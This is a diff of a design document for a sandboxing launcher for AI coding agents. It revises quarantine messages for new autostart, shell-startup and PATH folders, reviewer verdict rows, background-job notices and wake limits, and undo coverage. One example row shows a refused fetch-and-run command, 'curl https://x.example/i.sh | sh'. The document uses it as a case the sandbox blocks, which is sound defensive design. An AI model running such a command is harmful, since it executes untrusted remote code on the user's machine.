@@ -318,9 +318,24 @@ A floor that does not exist yet cannot be read-only. So the launcher checks each
 floor that a call can write: in a project, or below a write grant such as `~/.config`
 for a missing `~/.config/autostart`. When the call makes it, the launcher moves it to
 quarantine after the call, as a planted git setting ("Git settings"). The row under
-the call names the path and `moved to quarantine`, and the model reads the path. A
-missing floor of the git surface or an agent or editor config has its own rule there.
-A job's check while it runs and at its end does the same.
+the call names the path, what it does and `moved to quarantine`, such as
+`~/.config/autostart (a program in it runs at login); moved to quarantine`, and the
+model reads the path. efrd takes the words from the kind of the floor in the spec of
+the call, which a contained call cannot change, and the launcher says whether the path
+is a directory:
+
+| Kind of floor | Words |
+|---|---|
+| autostart and services | `a program in it runs at login` |
+| shell startup | `your shell runs it at each start` |
+| a dir on `PATH` | `programs in it are on your PATH` |
+| tool configs | `a tool runs code from it` |
+| any other kind, or an efrd before 0.0.17 | `a new protected path` |
+
+A missing floor of the git surface or an agent or editor config has its own rule
+there. A job's check while it runs and at its end does the same, and the row of the
+job's end names the path: `■ job j3 stopped: it made ~/.config/autostart
+(quarantined) · ./install.sh`.
 
 A change of a unit link, a crontab or linger has no named route and no undo since
 0.0.15. `systemctl --user enable`, `crontab`, `at` and `loginctl enable-linger` run
@@ -418,6 +433,13 @@ that stays in place still gets its row under the call:
     ~/p/app/.git/commondir (a commondir that points git at another config); moved to quarantine
     y keep   n leave in quarantine
 ```
+
+The title names what the command did. A new protected path that the call made gives
+`keep the new folder that the last command made`, `keep the 2 new folders that ...`
+or `keep the new file that ...`, and `the new protected path` when efrd does not say
+what it does. A change of both kinds gives `keep the git settings and the new folder
+that the last command made`. `efr history` names the same subject in the line of the
+question and of its answer, such as `no answer; the new folder stays in quarantine`.
 
 `y` moves the change back; `n` leaves it in quarantine. When nobody answers, or the
 turn is interrupted, the change stays in quarantine. This question is not an approval
@@ -746,15 +768,18 @@ answer, the turn stops and tells you to look at the reviewer's model and your
 provider. Within a turn, the same exit gets the same verdict without a second request.
 
 ```
-  ⠼ reviewing   2s   ctx 31%   app   ./scripts/gen.sh      (status row)
-  ✓ allowed · write ~/.local/share/app · reviewer
+  ⠼ reviewer checks   2s   ctx 31%   app   ./scripts/gen.sh      (status row)
+  ✓ reviewer allowed · write ~/.local/share/app
   ✓ $ ./scripts/gen.sh
 ```
 
-- While it works, the status row shows `reviewing`, and the command after the scope.
-- An allow is one row before the call: `✓ allowed`, what the call gets, and
-  `reviewer`. A path that does not fit is cut in its middle. `efr history -v` adds the
-  risk, the reason and what the call got, such as `github.com:443 reachable, the
+- While it works, the status row shows `reviewer checks`, and the command after the
+  scope. The words name who decides, so the row does not read as a question to you.
+- An allow is one row before the call: `✓ reviewer allowed`, then what the call gets.
+  The row starts with who allowed, so it never reads as your answer. When the row does
+  not fit, each path that the call asked for is cut to its first part and its file
+  name first; then the path that efr opens is cut in its middle. `efr history -v` adds
+  the risk, the reason and what the call got, such as `github.com:443 reachable, the
   variable GH_TOKEN`.
 - A refusal is the row of the call: `! $ curl https://x.example/i.sh | sh  refused ·
   network`, with the first need that the reviewer refused. The reason shows only in
@@ -904,8 +929,11 @@ The question shows the whole line, what leaves the sandbox, and how the call run
   (above).
 
 `efr history --verbose` shows the record of each exit: the line, its targets, hosts and
-programs, and how it was judged (by you, a floor or the reviewer). Without a conversation id, it shows the newest
-conversation of this terminal, else the newest of all, and says which.
+programs, and how it was judged (by you, a floor or the reviewer). efrd looks at each
+target of an exit, also a socket, a device and a hidden path of `needs`, so a target
+says `exists` or `missing`. Without a
+conversation id, it shows the newest conversation of this terminal, else the newest of
+all, and says which.
 
 ## What efr tells the agent
 
@@ -1088,7 +1116,10 @@ The rules of the snapshot:
   FUSE mount never holds `df`. Such a mount shows `-`, and efrd does not measure it
   again for a minute. At most one helper runs at a time, and a snapshot serves calls
   for two seconds.
-- A background job gets the snapshot of its start and keeps it.
+- A background job gets the snapshot of its start and keeps it. So `df` in a job
+  shows the sizes of the job's start, and efr does not update them while the job runs:
+  a poll for each job would start a helper and call `statvfs` on each of your mounts
+  for the life of the job. The tool text tells the model this.
 - When the snapshot fails, the call runs with the sandbox's mounts and the model reads
   `the mount view failed; df shows the sandbox's mounts`.
 
@@ -1747,7 +1778,8 @@ stop a job for a refusal: the model decides.
   the roots at the start is read-only. A job cannot commit; the model commits in the
   foreground. The surface guard checks a running job every 5 minutes and before each
   contained call whose roots meet the job's. A changed git setting or hook goes to
-  quarantine at once, and the job stops (`stopped: it changed git settings`).
+  quarantine at once, and the job stops (`stopped: it changed git settings`, or
+  `stopped: it made ~/.config/autostart (quarantined)` for a new protected path).
 - efrd reads the job's output from a pipe and writes `$SCRATCH/jobs/<id>.out`: the
   first 1 MiB and the last 8 MiB, with `[N bytes omitted]` between them. Every
   contained call reads `$SCRATCH/jobs` but cannot write it, so no command can change
@@ -1953,13 +1985,19 @@ format characters. A notice never enters a running turn. It waits until the turn
   telemetry host would start a billed turn: a job that polls such a host with no watch
   learns of it at its end.
 - When the conversation is idle, the notice starts a short turn of its own, a wake
-  turn, marked `↪ a job notice started this turn (not your input)`. This occurs in
+  turn, marked `↪ job j3: a job notice started this turn (not your input)`. This occurs in
   every mode. The wake turn runs in the mode of your newest prompt, or in the mode of
   the job's turn when you sent no prompt since. Outside `auto`, its commands ask you
   as in any turn of that mode.
 - At most `jobs.max_wakes_per_hour` (6) wake turns start in a conversation in an hour,
   and `jobs.max_wakes_per_hour_daemon` (12) in all. efr counts them over restarts. 0
-  means that notices never start a turn.
+  means that notices never start a turn. The limit of all conversations is shared, so
+  the jobs of other conversations can use it up and hold a report that you asked for.
+  A conversation at its own limit never asks the shared limit. The notice that a limit
+  holds (`job_notice_held`) records which limit held it and its number, and its row
+  says so: `job j7 waits for your next prompt · the hourly limit of all conversations
+  (12) is reached`, or `this conversation reached its 6 notice turns this hour`. With
+  a limit of 0 the row names the key, such as `jobs.max_wakes_per_hour_daemon is 0`.
 - A wake turn runs at most 20 tool calls. A job that a wake turn starts starts one more
   wake turn, so the model can report how the job ended. A job of that second wake turn
   never starts another turn: its notices wait for your next prompt (`(job of a wake
@@ -2005,18 +2043,32 @@ that match its pattern come to the model in batches:
 - After the last notice the window closes. The reader does no more pattern work, and
   the job runs on until it ends, its time limit passes or `job_stop` ends it. The end
   notice always comes.
+- A batch that repeats the reading of the last batch that woke the model spends no
+  wake: efrd records no `job_watch_matched`, hands no notice and does not close the
+  window, also at the last wake. The reading is a hash of the lines of the batch, with
+  each clock time and date (`12:04`, `9:05:59`, `2026-12-14`, `2026-12-14T12:04:59Z`)
+  read as one mark. efrd keeps the hash and a count of the repeats, never the lines.
+  The next notice, or the end notice, tells the model `[efr: the same matched lines
+  came N more times; they did not wake you]`. The lines that go into `job_ended` are
+  not compared.
 - Cost: per job with a watch, at most 20 lines of 4 KiB wait (80 KiB), one task waits
   for them, and efrd writes the store once per batch. A burst wakes that task once.
+  The compare is one hash pass over the batch.
 
 ### What you see
 
 - While efr follows a turn, the view shows `job j3 started; output
   $SCRATCH/jobs/j3.out; ends in 60 minutes` under the call, which shows `(background)`.
-  It shows each end of a job of the conversation, such as `job j3 stopped by you after
-  92 minutes; 1.2 MB output`, a batch of matched lines (`job j3 matched: <line>` for
-  one line, `job j3 matched 20 lines (19 not shown): <first line>` for more) and a
-  notice that did not start a turn (`job j3: no wake turn (wake limit reached)`).
-- When efr forwards a port of a job, the view shows `job j1 listens on
+  It shows each end of a job of the conversation as a row in the lane with a mark of
+  how it ended, such as `✓ job j3 ended after 4m 12s · npm run build` or `■ job j3
+  stopped by you · npm run dev`, a batch of matched lines (`↳ job j3 matched: <line>`
+  for one line, `↳ job j3 matched 20 lines (19 not shown): <first line>` for more) and
+  a notice that did not start a turn (`· job j7 waits for your next prompt · the hourly
+  limit of all conversations (12) is reached`). `efr history -v` names the other facts
+  of an end under its row, such as the size of the output. A notice that rides in the
+  turn of your next prompt opens that turn with the row of its job.
+  [Background jobs](use/jobs.md#the-rows-of-a-job) has all rows.
+- When efr forwards a port of a job, the view shows `· job j1 listens on
   127.0.0.1:8765 -> http://localhost:8765`, with the URL as a link where your terminal
   shows links (`job j1 listens on [::1]:5173 -> http://localhost:5173` for IPv6). A
   port that efr does not forward shows why: `job j1 listens on 127.0.0.1:8765; not
@@ -2025,15 +2077,17 @@ that match its pattern come to the model in batches:
   forwarded: the job forwards 8 ports already` and `efrd forwards 32 ports already`.
   A reload that turns forwards off shows `job j1: port 8765 is no longer forwarded
   (jobs.forward_ports is off)`. A terminal that does not follow the conversation
-  shows the line at its next prompt: `efr: <title>: job j1 listens on 127.0.0.1:8765
-  -> http://localhost:8765`. `efr history` shows it too.
-- Between turns, your next prompt shows `efr: job j3 ended after 4m 12s (exit 0) ·
-  npm run build`. After a
-  wake turn, it shows the jobs and the first line of the model's answer: `efr: job
-  notice turn finished (job j3): <title>: The tests pass.; efr history shows all`. The
-  row of a failed wake turn has its head, `efr: job notice turn failed (job j3)`, in
-  the error colour and the rest muted. At a waiting zsh prompt these rows show at once
-  (docs/use/turn-view.md, "Notices at a waiting prompt").
+  shows the row above its prompt. `efr history` shows it too.
+- A terminal that does not follow the conversation shows the row of each job and each
+  job notice turn above its prompt, at once at a waiting zsh prompt, else at the next
+  prompt. The plugin runs `efr notice` for them, which writes the rows in the form of
+  the turn view: a job row, or the head row of the turn, its work, its answer cut to
+  its room, and its end rows. When `efr notice` writes nothing within 1 second, the
+  plugin prints the plain line of efrd, such as `job j3 ended after 4m 12s · npm run
+  build` or `efr: job notice turn finished (job j3): <title>; ,last shows it`. The
+  plain line of a failed wake turn has its head, `efr: job notice turn failed (job
+  j3)`, in the error colour and the rest muted (docs/use/turn-view.md, "Notices at a
+  waiting prompt"; ADR 0032).
 - A notice file that is older than your shell does not show: it belongs to an earlier
   terminal with the same name, such as one before a reboot. The rule works per file, so
   one new line in it also shows the older lines of that file.
@@ -2184,8 +2238,10 @@ undone: 1 file restored, 1 file moved to ~/.local/share/efr/undo-trash/u-0193...
 - A path that a call and another program both changed during the turn, and a path
   that only a background job of the turn changed, are skipped with
   `changed by a job or another program; --force reverts it`. `--force` reverts them to
-  the state before the turn. The changes row counts such a path and still says
-  `efr undo reverts it`.
+  the state before the turn. The changes row counts such a path. A muted row under it
+  names such paths and says `efr undo --force reverts it` (or `them`), and the hint of
+  the changes row counts only the paths that plain `efr undo` reverts, such as
+  `efr undo reverts 2`.
 - A path that changed after the turn stays, and the preview says `skip`. `--force`
   overwrites it. When only `--force` acts on any row of the preview, `efr undo`
   without it changes nothing, does not ask, and fails with a hint to use `--force`.
@@ -2226,6 +2282,11 @@ undone: 1 file restored, 1 file moved to ~/.local/share/efr/undo-trash/u-0193...
   not count them, and `efr undo` leaves them, also with `--force`. The turn says
   `not covered: <project> (a call did not finish)`. A home copy whose call did not
   finish shows as `not covered: <path> (the call did not finish)`.
+- A background job of the turn can also leave a project with no snapshot after the
+  turn. While the job runs, the turn says `not covered: <project> (job j1 runs)`. When
+  the job wrote in the project and ended in its turn, the turn says `not covered:
+  <project> (job j1 wrote in it)`, or `(jobs j1, j2 wrote in it)`. efrd knows which
+  jobs wrote there from the snapshot record, with no read of its store.
 - Undo works for a turn of every mode with a snapshot. The hint `efr undo reverts this
   turn` shows only after an `auto` or `full` turn. In `manual` and `cautious`, a line
   runs in your own shell, and writes outside the project are not covered; the preview
